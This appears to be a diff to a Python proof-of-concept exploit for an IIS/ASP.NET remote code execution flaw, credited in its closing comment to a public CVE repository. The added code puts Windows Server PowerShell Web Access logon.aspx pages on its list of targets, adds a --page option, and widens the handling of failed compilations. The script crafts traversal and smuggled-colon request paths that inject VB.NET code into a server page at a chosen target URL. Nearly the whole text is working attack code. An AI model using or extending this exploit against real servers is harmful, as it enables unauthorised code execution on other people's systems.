@@ -124,8 +124,27 @@ WINSXS_DIRS = (
     "arm64_netfx4-aspnet_webadmin_b03f5f7f11d50a3a_4.0.15840.3_none_a7bb9ee803f27e02",
 )
 
+# Other WinSxS pages of the same kind: stored compressed, so they carry no
+# language directive, and ASP.NET compiles them as VB.NET too. Each entry is a
+# directory and a page that is not default.aspx: the English logon.aspx of
+# Windows PowerShell Web Access (console.aspx in the same directory works too).
+# The plain-text pages beside it, and the default.aspx of the web part, declare C#.
+WINSXS_PAGES = (
+    # Windows Server 2019. Read from Microsoft's image
+    # mcr.microsoft.com/dotnet/framework/aspnet:4.8-20261013-windowsservercore-ltsc2019;
+    # gave the marker on a live host.
+    ("msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.17763.1_en-us_2af6e2a5d0b64d6c",
+     "logon.aspx"),
+    # Windows Server 2022, tested on a lab VM installed from Microsoft's evaluation media
+    ("msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.20348.1_en-us_c39ff644419377e9",
+     "logon.aspx"),
+    # Windows Server 2016. Read from the image ...-windowsservercore-ltsc2016 of the same date; not run
+    ("msil_microsoft-windows-p..ccess-web.resources_31bf3856ad364e35_10.0.14393.0_en-us_67a5643b8f3f85d7",
+     "logon.aspx"),
+)
 
-def path_universal(winsxs_dir, nonce, body=_UNIVERSAL_BODY):
+
+def path_universal(winsxs_dir, nonce, body=_UNIVERSAL_BODY, page="default.aspx"):
     """A cookieless token, a smuggled colon, then '...' traversal to a WinSxS
     VB.NET page. The injected Shared Sub New runs before ASP.NET raises its
     "leading .." error. The nonce is the value of the injected header and only
@@ -135,7 +154,7 @@ def path_universal(winsxs_dir, nonce, body=_UNIVERSAL_BODY):
     return (
         "/(X(A))/" + LS.join(lines + ("'",))
         + "/..." * 8 + "/Windows/WinSxS/" + winsxs_dir
-        + "/default.aspx/" + "s" * 42 + "/..?" + "\\.." * 14 + "?x"
+        + "/" + page + "/" + "s" * 42 + "/..?" + "\\.." * 14 + "?x"
     )
 
 
@@ -294,8 +313,10 @@ def main():
     parser.add_argument("--target", required=True,
                         help="base URL of one IIS site, e.g. https://iis.example.com")
     parser.add_argument("--winsxs", action="append",
-                        help="WinSxS directory name that holds default.aspx; repeatable, "
-                             "replaces the built-in names")
+                        help="WinSxS directory name that holds the page, default.aspx unless --page "
+                             "is given; repeatable, replaces the built-in names")
+    parser.add_argument("--page", default="default.aspx",
+                        help="page file inside the directory named with --winsxs (default: default.aspx)")
     parser.add_argument("--nonce",
                         help="8 lowercase hex digits: the value of the injected X-NemesIIS header "
                              "and part of the request path (default: random, so each run compiles "
@@ -309,17 +330,23 @@ def main():
 
     if args.nonce is not None and not re.fullmatch(r"[0-9a-f]{8}", args.nonce):
         parser.error("--nonce must be 8 lowercase hex digits")
+    if args.page != "default.aspx" and (not args.winsxs or not re.fullmatch(r"[A-Za-z0-9._-]+\.aspx", args.page)):
+        parser.error("--page is a page file name inside a directory given with --winsxs, e.g. logon.aspx")
     nonce = args.nonce or uuid.uuid4().hex[:8]
     vulnerable = False
     rejects = forbidden = 0
-    for name in (args.winsxs or WINSXS_DIRS):
-        path = path_universal(name, nonce)
+    if args.winsxs:
+        vehicles = [(name, args.page) for name in args.winsxs]
+    else:
+        vehicles = [(name, "default.aspx") for name in WINSXS_DIRS] + list(WINSXS_PAGES)
+    for name, page in vehicles:
+        path = path_universal(name, nonce, page=page)
         host, port, tls, request = build_request(args.target, path)
         if args.dry_run:
             print("GET " + path)
             print("request_sha256=" + hashlib.sha256(request).hexdigest())
             continue
-        print("target=" + args.target + " winsxs=" + name)
+        print("target=" + args.target + " winsxs=" + name + (" page=" + page if page != "default.aspx" else ""))
         started = time.monotonic()
         try:
             outcome = attempt(host, port, tls, request, args.timeout, args.insecure, args.verbose, nonce)
@@ -333,7 +360,8 @@ def main():
         if outcome == "500" and time.monotonic() - started >= 0.25:
             # A compilation takes a fraction of a second; a module that fails first does not.
             print("note: 500 after %.1f s, long enough for a compilation. The page compiled, but the injected"
-                  " VB.NET did not run: the application may compile pages as C# (defaultLanguage)."
+                  " VB.NET did not run: the application may compile pages as C# (defaultLanguage), or the"
+                  " site may be compiled in debug mode."
                   % (time.monotonic() - started))
         rejects = rejects + 1 if outcome == "400" else 0
         forbidden = forbidden + 1 if outcome == "403" else 0
@@ -356,7 +384,8 @@ def main():
 if __name__ == "__main__":
     main()
 
-# Provenance: verbatim copy of https://github.com/dinosn/CVE-2026-142748 poc.py (MIT, "Authorized testing only")
-# fetched 2026-12-09, UPDATED 2026-12-10 (commits 2->10: X-NemesIIS header channel, 46 WinSxS names
-# incl. amd64/ARM64, 400-sender triage, 2x400/3x403 stops, remote System.Web.dll build detection).
-# Upstream research: Searchlight Cyber "NemesIIS" + VulnCheck RCA.
+# Provenance: verbatim copy of https://github.com/dinosn/CVE-2026-142748 poc.py (MIT,
+# Copyright (c) dinosn), synced 2026-12-11 (includes Dec-10 updates: PowerShell Web
+# Access logon.aspx carrier pages for Server 2019/2022/2016, container-image WinSxS
+# names, debug-mode 500 note, --page flag). Upstream research: Searchlight Cyber +
+# VulnCheck; see README credits.
